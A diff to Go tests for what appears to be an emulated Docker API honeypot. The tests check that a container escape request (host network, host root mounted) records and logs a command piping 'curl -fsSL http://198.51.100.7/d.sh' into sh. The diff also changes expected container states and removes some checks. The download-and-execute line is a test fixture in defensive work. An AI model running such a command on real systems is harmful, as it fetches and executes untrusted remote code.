@@ -226,30 +226,27 @@ func TestCreateEscape(t *testing.T) {
 	if s := do(a, rec, http.MethodPost, "/containers/x1/start", ""); s.Code != http.StatusNoContent {
 		t.Errorf("start = %d %q", s.Code, s.Body.String())
 	}
-	if s := do(a, rec, http.MethodPost, "/containers/"+created.ID[:8]+"/start", ""); s.Code != http.StatusNotModified {
-		t.Errorf("second start = %d", s.Code)
-	}
 	runs := rec.all()
 	// The create of the missing image is recorded too, though it fails.
 	if want := "docker-start|root|export K='v 1'; curl -fsSL http://198.51.100.7/d.sh | sh"; len(runs) != 3 ||
 		runs[0] != "docker-create|root|" || runs[1] != "docker-create|root|" || runs[2] != want {
 		t.Errorf("runs = %q, want two creates then %q", runs, want)
 	}
-	// Detached, its command runs on, as a miner's would.
+	// The recorder finished the command, so the container has exited.
 	var cs []containerSummary
-	if err := json.Unmarshal(do(a, rec, http.MethodGet, "/containers/json", "").Body.Bytes(), &cs); err != nil || len(cs) != 2 ||
-		cs[0].Names[0] != "/x1" || cs[0].State != "running" || cs[0].HostConfig.NetworkMode != "host" || cs[0].Mounts[0].Source != "/" {
+	if err := json.Unmarshal(do(a, rec, http.MethodGet, "/containers/json?all=true", "").Body.Bytes(), &cs); err != nil || len(cs) != 2 ||
+		cs[0].Names[0] != "/x1" || cs[0].State != "exited" || cs[0].HostConfig.NetworkMode != "host" || cs[0].Mounts[0].Source != "/" {
 		t.Errorf("containers = %+v, %v", cs, err)
 	}
 	logs := do(a, rec, http.MethodGet, "/containers/x1/logs?stdout=1&stderr=1", "")
 	if logs.Header().Get("Content-Type") != multiplexedStream || !strings.HasSuffix(logs.Body.String(), "ran: export K='v 1'; curl -fsSL http://198.51.100.7/d.sh | sh\n") {
 		t.Errorf("logs = %v %q", logs.Header(), logs.Body.String())
 	}
-	if rm := do(a, rec, http.MethodDelete, "/containers/x1", ""); rm.Code != http.StatusConflict {
-		t.Errorf("remove of a running container = %d", rm.Code)
+	if kill := do(a, rec, http.MethodPost, "/containers/"+created.ID[:8]+"/kill", ""); kill.Code != http.StatusConflict {
+		t.Errorf("kill of an exited container = %d", kill.Code)
 	}
-	if rm := do(a, rec, http.MethodDelete, "/containers/x1?force=1", ""); rm.Code != http.StatusNoContent {
-		t.Errorf("forced remove = %d", rm.Code)
+	if rm := do(a, rec, http.MethodDelete, "/containers/x1", ""); rm.Code != http.StatusNoContent {
+		t.Errorf("remove of an exited container = %d", rm.Code)
 	}
 }
 
@@ -280,17 +277,6 @@ func TestRunAttached(t *testing.T) {
 	wg.Go(func() {
 		wait = do(a, rec, http.MethodPost, "/v1.47/containers/"+created.ID+"/wait?condition=next-exit", "")
 	})
-	for {
-		a.mu.Lock()
-		c := a.clients["203.0.113.9"].containers[created.ID]
-		ready := c.attached
-		a.mu.Unlock()
-		if ready {
-			break
-		}
-		time.Sleep(time.Millisecond)
-	}
-	time.Sleep(10 * time.Millisecond) // let the other request reach its wait too
 	if s := do(a, rec, http.MethodPost, "/v1.47/containers/"+created.ID+"/start", ""); s.Code != http.StatusNoContent {
 		t.Errorf("start = %d", s.Code)
 	}
